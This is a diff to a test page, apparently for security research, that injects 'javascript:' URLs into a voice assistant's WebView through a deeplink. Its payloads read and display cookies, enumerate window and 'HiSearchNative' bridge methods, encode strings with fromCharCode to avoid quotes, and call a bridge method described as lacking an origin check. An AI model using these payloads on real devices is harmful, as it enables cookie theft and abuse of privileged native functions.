@@ -29,6 +29,7 @@
 <a id="p11" href="#">P11</a>
 <a id="p12" href="#">P12</a>
 <a id="p13" href="#">P13</a>
+<a id="p14" href="#">P14</a>
 
 <h3>按钮</h3>
 <button id="b1">Q1</button>
@@ -44,12 +45,38 @@ function dl(u) { return 'vassistant://voice/main?page=CustomWebPage&launchFrom=d
 function chr() { return 'String.fromCharCode(' + Array.prototype.slice.call(arguments).join(',') + ')'; }
 
 var P = {
-  p8:  'javascript:document.write(' + chr(60,104,49,62,67,76,79,85,68,88,76,65,66,60,47,104,49,62) + ')',
-  p9:  'javascript:console.log(document.cookie);console.log(navigator.userAgent);console.log(document.body.innerText)',
-  p10: 'javascript:console.log(Object.getOwnPropertyNames(window))',
-  p11: 'javascript:window.HiSearchNative.openDeeplinkOrH5(location.host,location.pathname,location.origin)',
-  p12: 'javascript:location.href=' + chr(118,97,115,115,105,115,116,97,110,116,58,47,47,118,111,105,99,101,47,109,97,105,110,63,112,97,103,101,61,67,117,115,116,111,109,87,101,98,80,97,103,101),
-  p13: "javascript:document.write('<h1>CLOUDXLAB_QUOTE</h1>')"
+  // P8 标记
+  p8: 'javascript:document.write(' + chr(60,104,49,62,67,76,79,85,68,88,76,65,66,60,47,104,49,62) + ')',
+
+  // P9 cookie + UA（屏幕显示 + hilog）
+  p9: 'javascript:'
+    + 'document.write(document.cookie+' + chr(10,45,45,45,10) + '+navigator.userAgent);'
+    + 'console.log(document.cookie);'
+    + 'console.log(navigator.userAgent)',
+
+  // P10 对象类型的 window 属性（typeof window 代替字符串比较，避免引号）
+  p10: 'javascript:'
+    + 'document.write(Object.getOwnPropertyNames(window).filter(function(n){return typeof window[n]==typeof window}).join(1));'
+    + 'console.log(Object.getOwnPropertyNames(window).filter(function(n){return typeof window[n]==typeof window}).join(1))',
+
+  // P11 HiSearchNative 实际可调用方法
+  p11: 'javascript:'
+    + 'document.write(Object.getOwnPropertyNames(window.HiSearchNative).join(1));'
+    + 'console.log(Object.getOwnPropertyNames(window.HiSearchNative).join(1))',
+
+  // P12 调用无来源校验的同步方法
+  p12: 'javascript:'
+    + 'document.write(111);'
+    + 'window.HiSearchNative.jumpToShoppingPage(location.host);'
+    + 'console.log(1)',
+
+  // P13 调用有来源校验的方法（对照）
+  p13: 'javascript:'
+    + 'document.write(window.HiSearchNative.checkAppInstalled(location.host));'
+    + 'console.log(window.HiSearchNative.checkAppInstalled(location.host))',
+
+  // P14 带引号对照
+  p14: "javascript:document.write('<h1>CLOUDXLAB_QUOTE</h1>')"
 };
 
 Object.keys(P).forEach(function (k) {
